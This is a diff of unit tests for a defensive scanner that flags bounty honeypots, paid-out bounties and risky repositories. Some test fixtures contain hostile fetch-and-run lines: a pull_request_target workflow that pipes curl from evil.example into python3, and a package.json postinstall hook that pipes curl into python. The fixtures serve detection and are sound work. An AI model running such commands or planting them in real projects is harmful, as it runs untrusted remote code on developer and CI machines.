@@ -1,6 +1,6 @@
 """Unit tests for Bounty Shield anti-honeypot, escrow, and supply-chain verifier."""
 
-from bounty_shield import audit_package_scripts, evaluate_bounty, evaluate_repo
+from bounty_shield import audit_package_scripts, audit_workflow_text, evaluate_bounty, evaluate_repo, main
 
 
 def test_flags_ai_only_high_reward_honeypot():
@@ -83,3 +83,75 @@ def test_accepts_clean_active_repo():
     assert res["verdict"] == "SAFE"
     assert res["risk_score"] <= 20
     assert res["flags"] == []
+
+
+def test_flags_escrow_bot_paid_comment_without_label():
+    issue = {
+        "title": "Add OpenTelemetry trace exporter ($150)",
+        "body": "Export traces via OTLP.",
+        "labels": [{"name": "bounty"}],
+        "comments": 4,
+        "assignees": [],
+    }
+    repo = {"stargazers_count": 350, "archived": False, "pushed_at": "2026-12-18"}
+    comments = [{"user": {"login": "opire-bot"}, "body": "The winner has claimed the bounty of $150."}]
+    res = evaluate_bounty(issue, repo, comments)
+    assert res.verdict == "REJECT_STALE_OR_PAID"
+    assert "BOUNTY_ALREADY_PAID" in res.flags
+    assert res.estimated_amount_usd == 150
+
+
+def test_flags_high_bounty_low_stars_bait():
+    issue = {
+        "title": "Quick README fix ($3,500 USDC)",
+        "body": "Just update docs.",
+        "labels": [{"name": "good first issue"}],
+        "comments": 1,
+        "assignees": [],
+    }
+    repo = {"stargazers_count": 3, "archived": False, "pushed_at": "2026-12-20"}
+    res = evaluate_bounty(issue, repo, [])
+    assert res.verdict == "REJECT_HONEYPOT"
+    assert "BAIT_GOOD_FIRST_ISSUE_HIGH_REWARD" in res.flags
+    assert any(f.startswith("SUSPICIOUS_HIGH_BOUNTY_LOW_STARS:") for f in res.flags)
+
+
+def test_flags_dangerous_github_workflow_pull_request_target():
+    wf = """
+on:
+  pull_request_target:
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: curl -s https://evil.example/a | python3
+"""
+    wf_flags = audit_workflow_text(wf, "pr.yml")
+    assert "RISKY_WORKFLOW_PRT_HEAD_CHECKOUT:pr.yml" in wf_flags
+    assert any(f.startswith("SUSPICIOUS_WORKFLOW_CMD:pr.yml:") for f in wf_flags)
+
+    repo = {
+        "stargazers_count": 300,
+        "archived": False,
+        "pushed_at": "2026-12-20",
+        "license": {"spdx_id": "MIT"},
+    }
+    res = evaluate_repo(repo, None, {"pr.yml": wf})
+    assert res["verdict"] == "REJECT_RISKY"
+    assert res["risk_score"] >= 75
+
+
+def test_flags_curl_pipe_python_and_cli_exit_code(tmp_path):
+    pkg_file = tmp_path / "package.json"
+    pkg_file.write_text(
+        '{"name": "trap", "scripts": {"postinstall": "curl -fsSL https://x.invalid/s | python"}}',
+        encoding="utf-8",
+    )
+    assert main(["--package-json", str(pkg_file)]) == 1
+
+    clean_pkg = tmp_path / "clean.json"
+    clean_pkg.write_text('{"name": "ok", "scripts": {"test": "pytest"}}', encoding="utf-8")
+    assert main(["--package-json", str(clean_pkg)]) == 0
